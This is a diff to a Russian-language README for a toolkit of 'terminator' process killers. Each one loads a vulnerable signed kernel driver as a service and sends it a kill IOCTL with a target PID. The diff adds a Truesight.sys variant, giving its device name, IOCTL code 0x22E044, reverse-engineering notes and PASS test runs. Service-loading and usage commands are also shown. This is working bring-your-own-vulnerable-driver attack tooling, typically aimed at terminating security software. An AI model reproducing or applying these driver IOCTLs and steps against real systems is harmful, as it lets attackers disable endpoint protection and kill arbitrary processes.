@@ -15,6 +15,7 @@
 | `terminator_wsftprm.exe` | `wsftprm.sys` | `\\.\Warsaw_PM` | PASS (run4) |
 | `terminator_NSecKrnl.exe` | `NSecKrnl.sys` | `\\.\NSecKrnl`, IOCTL `0x2248E0` (QWORD PID; драйвер всегда возвращает `STATUS_UNSUCCESSFUL` → Error 31 в логе — это норма, килл выполняется) | PASS (run5, 12.12.2026) |
 | `terminator_ZYArKit.exe` | `ZYArKit.sys` | `\\.\ZyArk`, IOCTL `0x22CEF0` (буфер 2108 B, PID внутри) | PASS (run6, 12.12.2026) |
+| `terminator_Truesight.exe` | `Truesight.sys` | `\\.\TrueSight`, IOCTL `0x22E044` (DWORD PID; RE: третья cmp-ветка диспетчера `mov eax,0x22e044; je` → open→`ZwTerminateProcess`→close, примитивы runtime-resolved) | PASS (run7, 12.12.2026) |
 
 Всё работает по одной схеме: драйвер грузится как сервис → `CreateFileW(device)` →
 `DeviceIoControl(IOCTL_KILL, PID)`.
@@ -35,7 +36,7 @@ sc.exe start kvcore
 terminator_kvcore.exe -proc victim.exe
 ```
 
-Прочие сервисные имена: `Alinubx`, `DCRCVDrv`, `eb`, `GoFly64`, `PoisonX`, `wsftprm`, `NSecKrnl`, `ZyArk`
+Прочие сервисные имена: `Alinubx`, `DCRCVDrv`, `eb`, `GoFly64`, `PoisonX`, `wsftprm`, `NSecKrnl`, `ZyArk`, `Truesight`
 (имя сервиса = имя варианта).
 
 После теста: `sc.exe stop <svc> && sc.exe delete <svc>`.
